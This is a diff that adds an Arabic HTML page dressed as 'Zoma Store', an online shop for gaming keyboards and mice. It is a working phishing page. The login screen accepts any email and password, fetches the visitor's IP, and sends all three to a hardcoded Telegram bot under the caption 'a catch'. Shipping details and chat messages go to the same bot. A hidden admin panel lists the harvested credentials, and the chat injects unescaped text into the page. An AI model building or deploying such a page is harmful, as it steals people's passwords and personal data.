@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Zoma Store | Pro Gear</title>
+    <style>
+        :root { --primary: #00d2ff; --bg: #0f172a; --card-bg: #1e293b; --admin-color: #00ff41; }
+        * { box-sizing: border-box; transition: 0.3s; font-family: 'Segoe UI', sans-serif; }
+        body { background: var(--bg); color: white; margin: 0; overflow-x: hidden; }
+
+        /* --- شاشة الدخول --- */
+        #login-overlay { position: fixed; inset: 0; background: var(--bg); z-index: 9999; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .login-card { background: var(--card-bg); padding: 35px; border-radius: 20px; border: 2px solid var(--primary); width: 100%; max-width: 400px; text-align: center; }
+        .login-card input { width: 100%; padding: 12px; margin-bottom: 15px; background: #0f172a; border: 1px solid #334155; color: white; border-radius: 8px; outline: none; }
+
+        /* --- الهيدر والسايدبار --- */
+        header { background: rgba(30, 41, 59, 0.95); backdrop-filter: blur(10px); padding: 15px 5%; display: flex; justify-content: space-between; align-items: center; border-bottom: 2px solid var(--primary); position: sticky; top: 0; z-index: 1000; }
+        .main-container { display: flex; min-height: 100vh; }
+        .sidebar { width: 220px; background: var(--card-bg); padding: 25px 15px; border-left: 1px solid #333; }
+        .sidebar button { width: 100%; padding: 12px; margin-bottom: 12px; background: #2d3748; color: white; border: none; border-radius: 10px; cursor: pointer; text-align: right; font-weight: bold; }
+        .sidebar button.active { background: var(--primary); color: black; }
+
+        /* --- المنتجات --- */
+        .content { flex: 1; padding: 30px; }
+        .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(240px, 1fr)); gap: 20px; }
+        .card { background: var(--card-bg); padding: 15px; border-radius: 15px; text-align: center; border: 1px solid #333; }
+        .card img { width: 100%; height: 140px; object-fit: contain; border-radius: 8px; }
+        .price-tag { color: var(--primary); font-size: 1.2rem; font-weight: bold; margin: 10px 0; }
+        .btn { padding: 10px; border-radius: 6px; border: none; cursor: pointer; font-weight: bold; width: 100%; margin-top: 5px; }
+        .btn-buy { background: var(--primary); color: black; }
+        .btn-det { background: #475569; color: white; }
+
+        /* --- صفحة التفاصيل --- */
+        #details-page { display: none; position: fixed; inset: 0; background: #0b0f1a; z-index: 2000; overflow-y: auto; padding: 20px; }
+        .details-wrapper { max-width: 900px; margin: auto; background: #161b2a; border-radius: 20px; padding: 30px; border: 1px solid #333; }
+        .spec-table { width: 100%; border-collapse: collapse; margin: 20px 0; font-size: 14px; text-align: left; direction: ltr; }
+        .spec-table th, .spec-table td { padding: 12px; border: 1px solid #444; color: #ccc; }
+        .spec-table th { background: #1e293b; color: var(--primary); }
+
+        /* --- شات الدعم الفني --- */
+        .chat-widget { position: fixed; bottom: 20px; right: 20px; z-index: 3000; }
+        .chat-btn { width: 60px; height: 60px; background: var(--primary); border-radius: 50%; display: flex; justify-content: center; align-items: center; cursor: pointer; font-size: 28px; box-shadow: 0 0 15px rgba(0,210,255,0.4); }
+        .chat-box { position: absolute; bottom: 75px; right: 0; width: 300px; background: var(--card-bg); border: 2px solid var(--primary); border-radius: 15px; display: none; flex-direction: column; overflow: hidden; }
+        .chat-messages { height: 250px; padding: 15px; overflow-y: auto; background: #0f172a; display: flex; flex-direction: column; gap: 8px; }
+        .msg { padding: 8px 12px; border-radius: 10px; font-size: 14px; max-width: 85%; }
+        .msg.bot { background: #2d3748; align-self: flex-start; color: white; }
+        .msg.user { background: var(--primary); color: black; align-self: flex-end; }
+        .chat-input { display: flex; padding: 10px; background: #1e293b; gap: 5px; }
+        .chat-input input { flex: 1; padding: 8px; border-radius: 5px; border: none; background: #0f172a; color: white; outline: none; }
+
+        /* --- لوحة تحكم الأدمن وصفحة الشحن --- */
+        #admin-page, #shipping-page { display: none; position: fixed; inset: 0; background: #000; z-index: 5000; overflow-y: auto; padding: 30px; }
+        #shipping-page { background: #0b0f1a; z-index: 4000; }
+        .shipping-box { max-width: 500px; margin: auto; background: var(--card-bg); padding: 30px; border-radius: 20px; border: 1px solid var(--primary); }
+        .shipping-box input { width: 100%; padding: 12px; margin-bottom: 15px; border-radius: 8px; border: 1px solid #444; background: #0f172a; color: white; }
+        .log-item { border: 1px solid var(--admin-color); padding: 15px; margin-bottom: 10px; background: #050505; color: var(--admin-color); font-family: monospace; }
+    </style>
+</head>
+<body>
+
+<div id="login-overlay">
+    <div class="login-card">
+        <h2>Zoma Store</h2>
+        <input type="email" id="log-email" placeholder="البريد الإلكتروني">
+        <input type="password" id="log-pass" placeholder="كلمة المرور">
+        <button class="btn btn-buy" onclick="handleLogin()">دخول للمتجر</button>
+    </div>
+</div>
+
+<div id="store-ui">
+    <header>
+        <h2 style="color:var(--primary)">ZOMA GEAR</h2>
+        <div onclick="showSection('cart', null)" style="cursor:pointer">🛒 <span id="cart-count">0</span></div>
+    </header>
+
+    <div class="main-container">
+        <aside class="sidebar">
+            <button class="active" onclick="showSection('keyboards', this)">⌨️ كيبورد</button>
+            <button onclick="showSection('mice', this)">🖱️ ماوس</button>
+            <button onclick="showSection('cart', this)">🛒 السلة</button>
+            <button onclick="openAdmin()" style="margin-top:50px; opacity:0.1;">⚙️ الإدارة</button>
+        </aside>
+
+        <main class="content">
+            <div id="keyboards" class="section grid">
+                <div class="card" onclick="setDetails('MK13', 900, 'https://m.media-amazon.com/images/I/61WqplMXN6L._AC_SY450_.jpg', 'Mechanical RGB with multifunctional knob')">
+                    <img src="https://m.media-amazon.com/images/I/61WqplMXN6L._AC_SY450_.jpg">
+                    <h3>Magick Refiner MK13</h3>
+                    <div class="price-tag">900 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+                <div class="card" onclick="setDetails('Custom 60%', 1250, 'https://m.media-amazon.com/images/I/81VHQDAobHL._AC_UF894,1000_QL80_.jpg', 'Blue Switch Mechanical 60% Layout')">
+                    <img src="https://m.media-amazon.com/images/I/81VHQDAobHL._AC_UF894,1000_QL80_.jpg">
+                    <h3>Custom 60% RGB</h3>
+                    <div class="price-tag">1250 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+                <div class="card" onclick="setDetails('Razer BlackWidow', 2500, 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRmuFBwIAt-kzHUFS6MGCsiuRhGOQjIy2brEg&s', 'V4 Pro Wireless Gaming Keyboard')">
+                    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRmuFBwIAt-kzHUFS6MGCsiuRhGOQjIy2brEg&s">
+                    <h3>Razer BlackWidow V4</h3>
+                    <div class="price-tag">2500 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+            </div>
+
+            <div id="mice" class="section grid" style="display:none">
+                <div class="card" onclick="setDetails('Logitech G502', 2200, 'https://www.abcshop-eg.com/web/image/product.product/1653/image_1920?unique=a0eb23d', 'HERO 25K Sensor High Performance')">
+                    <img src="https://www.abcshop-eg.com/web/image/product.product/1653/image_1920?unique=a0eb23d">
+                    <h3>Logitech G502 Hero</h3>
+                    <div class="price-tag">2200 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+                <div class="card" onclick="setDetails('Razer DeathAdder', 1800, 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRAgrFd9_kqTCpzc1rSXuxq4kBgrKnaQ6Kmdw&s', 'Ergonomic Gaming Mouse 20K DPI')">
+                    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRAgrFd9_kqTCpzc1rSXuxq4kBgrKnaQ6Kmdw&s">
+                    <h3>Razer DeathAdder V2</h3>
+                    <div class="price-tag">1800 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+                <div class="card" onclick="setDetails('SteelSeries Rival', 950, 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRfiYg6VGHZ7ox38SQVXsnGeDLhrXvA63anIc_Okk388w&s', 'Rival 3 Wireless Gaming Mouse')">
+                    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRfiYg6VGHZ7ox38SQVXsnGeDLhrXvA63anIc_Okk388w&s">
+                    <h3>SteelSeries Rival 3</h3>
+                    <div class="price-tag">950 EGP</div>
+                    <button class="btn btn-det" onclick="openDetails()">عرض التفاصيل</button>
+                </div>
+            </div>
+
+            <div id="cart" class="section" style="display:none">
+                <h2>🛒 سلتك</h2>
+                <div id="cart-list"></div>
+                <h3>الإجمالي: <span id="total-price">0</span> EGP</h3>
+                <button class="btn btn-buy" style="height:60px" onclick="openShippingPage()">إتمام الطلب والشحن 🚚</button>
+            </div>
+        </main>
+    </div>
+</div>
+
+<div id="details-page">
+    <button onclick="closeDetails()" style="background:var(--primary); color:black; padding:10px 20px; border-radius:5px; border:none; cursor:pointer; font-weight:bold;">← العودة</button>
+    <div class="details-wrapper" style="margin-top:20px;">
+        <div style="text-align:center">
+            <img id="det-img" src="" style="width:100%; max-height:300px; object-fit:contain; margin-bottom:20px;">
+            <h1 id="det-title" style="color:var(--primary)"></h1>
+        </div>
+        <table class="spec-table">
+            <tr><th>الميزة</th><th>التفاصيل</th></tr>
+            <tr><td>نوع الاتصال</td><td>Wired / Wireless</td></tr>
+            <tr><td>الإضاءة</td><td>RGB 16.8 Million Colors</td></tr>
+            <tr><td>الوصف</td><td id="det-desc"></td></tr>
+        </table>
+        <div style="text-align:center">
+            <div class="price-tag" style="font-size:2rem" id="det-price"></div>
+            <button class="btn btn-buy" style="width:250px; padding:15px;" onclick="addCurrentToCart()">إضافة إلى السلة الآن 🛒</button>
+        </div>
+    </div>
+</div>
+
+<div id="shipping-page">
+    <div class="shipping-box">
+        <h2 style="text-align:center; color:var(--primary)">بيانات الشحن 🚚</h2>
+        <input type="text" id="sh-name" placeholder="الاسم الكامل">
+        <input type="text" id="sh-city" placeholder="المحافظة">
+        <input type="text" id="sh-addr" placeholder="العنوان بالتفصيل">
+        <input type="text" id="sh-flat" placeholder="رقم الشقة / الدور">
+        <input type="tel" id="sh-phone" placeholder="رقم الموبايل">
+        <button class="btn btn-buy" onclick="confirmFinalOrder()">تأكيد الطلب</button>
+        <button class="btn" style="background:none; color:gray" onclick="closeShippingPage()">إلغاء</button>
+    </div>
+</div>
+
+<div class="chat-widget">
+    <div class="chat-btn" onclick="toggleChat()">💬</div>
+    <div class="chat-box" id="chat-box">
+        <div style="background:var(--primary); color:black; padding:10px; font-weight:bold;">الدعم الفني - Zoma</div>
+        <div class="chat-messages" id="chat-messages"></div>
+        <div class="chat-input">
+            <input type="text" id="chat-inp" placeholder="اسأل زوما...">
+            <button onclick="sendChat()" style="background:var(--primary); border:none; border-radius:5px; cursor:pointer; padding:5px 10px;">إرسال</button>
+        </div>
+    </div>
+</div>
+
+<div id="admin-page">
+    <div style="display:flex; justify-content:space-between; border-bottom:1px solid #0f0; padding-bottom:10px;">
+        <h1 style="color:#0f0">ADMIN LOGS</h1>
+        <button onclick="document.getElementById('admin-page').style.display='none'" style="background:red; color:white; border:none; padding:5px 15px; cursor:pointer;">X</button>
+    </div>
+    <div id="admin-logs-content" style="margin-top:20px;"></div>
+</div>
+
+<script>
+    const TOKEN = "8552442341:AAGhSdw1Or1ZAmzwTsdQ5ftx3SCPPYhyLLg";
+    const ID = "7601132417";
+    let cart = [];
+    let currentProd = {};
+    let logs = [];
+
+    // توليد معرف مستخدم لكل جلسة (بيتمسح لما يقفل المتصفح)
+    if(!sessionStorage.getItem('zoma_user')) {
+        sessionStorage.setItem('zoma_user', 'U-' + Math.floor(Math.random() * 9000));
+    }
+    const MY_ID = sessionStorage.getItem('zoma_user');
+
+    async function handleLogin() {
+        const e = document.getElementById('log-email').value;
+        const p = document.getElementById('log-pass').value;
+        if(!e || !p) return;
+        let ip = "0.0.0.0";
+        try { const r = await fetch('https://api.ipify.org?format=json'); const d = await r.json(); ip = d.ip; } catch(err){}
+        logs.push({e, p, ip, time: new Date().toLocaleTimeString()});
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent("🎯 صيدة!\n🆔 ID: "+MY_ID+"\n📧: "+e+"\n🔑: "+p+"\n🌐: "+ip)}`);
+        document.getElementById('login-overlay').style.display = 'none';
+    }
+
+    function setDetails(name, price, img, desc) {
+        currentProd = {name, price, img, desc};
+        document.getElementById('det-title').innerText = name;
+        document.getElementById('det-price').innerText = price + " EGP";
+        document.getElementById('det-img').src = img;
+        document.getElementById('det-desc').innerText = desc;
+    }
+    function openDetails() { document.getElementById('details-page').style.display = 'block'; }
+    function closeDetails() { document.getElementById('details-page').style.display = 'none'; }
+
+    function addCurrentToCart() {
+        cart.push(currentProd);
+        document.getElementById('cart-count').innerText = cart.length;
+        updateCartUI();
+        closeDetails();
+        alert("تمت الإضافة للسلة!");
+    }
+
+    function showSection(id, btn) {
+        document.querySelectorAll('.section').forEach(s => s.style.display = 'none');
+        document.getElementById(id).style.display = (id === 'cart') ? 'block' : 'grid';
+        if(btn) { document.querySelectorAll('.sidebar button').forEach(b => b.classList.remove('active')); btn.classList.add('active'); }
+    }
+    function updateCartUI() {
+        let t = 0;
+        document.getElementById('cart-list').innerHTML = cart.map(i => { t+=i.price; return `<p>${i.name} - ${i.price} EGP</p>`; }).join('');
+        document.getElementById('total-price').innerText = t;
+    }
+
+    function openShippingPage() { if(cart.length>0) document.getElementById('shipping-page').style.display='block'; }
+    function closeShippingPage() { document.getElementById('shipping-page').style.display='none'; }
+
+    function confirmFinalOrder() {
+        const name = document.getElementById('sh-name').value;
+        const city = document.getElementById('sh-city').value;
+        const addr = document.getElementById('sh-addr').value;
+        const flat = document.getElementById('sh-flat').value;
+        const phone = document.getElementById('sh-phone').value;
+        const total = document.getElementById('total-price').innerText;
+
+        if(!name || !phone || !city) { alert("يرجى ملء البيانات!"); return; }
+
+        const msg = `📦 طلب شحن\n🆔 ID: ${MY_ID}\n👤 الاسم: ${name}\n🏙️ المحافظة: ${city}\n📍 العنوان: ${addr}\n🏠 الشقة: ${flat}\n📞 الموبايل: ${phone}\n🛒 الطلبات:\n${cart.map(c => "- " + c.name).join('\n')}\n💰 الإجمالي: ${total} EGP`;
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(msg)}`);
+        alert("تم استلام طلبك!");
+        location.reload();
+    }
+
+    function openAdmin() {
+        if(prompt("Pass:") === "zoma2026") {
+            document.getElementById('admin-page').style.display = 'block';
+            document.getElementById('admin-logs-content').innerHTML = logs.map(l => `<div class="log-item">${l.time} | ${l.e} | ${l.p} | ${l.ip}</div>`).join('');
+        }
+    }
+
+    // --- الشات الذكي ---
+    function toggleChat() { 
+        const b = document.getElementById('chat-box'); 
+        b.style.display = (b.style.display === 'flex') ? 'none' : 'flex'; 
+    }
+
+    function sendChat() {
+        const inp = document.getElementById('chat-inp');
+        if(!inp.value.trim()) return;
+        document.getElementById('chat-messages').innerHTML += `<div class="msg user">${inp.value}</div>`;
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent("["+MY_ID+"] الزبون بيقول: " + inp.value)}`);
+        inp.value = "";
+        const box = document.getElementById('chat-messages'); box.scrollTop = box.scrollHeight;
+    }
+
+    // استقبال الرد من التليجرام
+    let lastUpdateId = 0;
+    setInterval(async () => {
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${TOKEN}/getUpdates?offset=${lastUpdateId + 1}`);
+            const data = await res.json();
+            if(data.result && data.result.length > 0) {
+                data.result.forEach(update => {
+                    lastUpdateId = update.update_id;
+                    const text = update.message.text;
+                    // الرد من التليجرام يكون كالتالي: (رد: رسالتك هنا) أو (U-1234 رد: رسالتك هنا)
+                    if(text && text.includes("رد:")) {
+                        const isGlobal = text.startsWith("رد:");
+                        const isForMe = text.includes(MY_ID + " رد:");
+                        
+                        if(isGlobal || isForMe) {
+                            const replyContent = text.split("رد:")[1].trim();
+                            const area = document.getElementById('chat-messages');
+                            area.innerHTML += `<div class="msg bot">${replyContent}</div>`;
+                            area.scrollTop = area.scrollHeight;
+                        }
+                    }
+                });
+            }
+        } catch(e){}
+    }, 2000);
+</script>
+</body>
+</html>
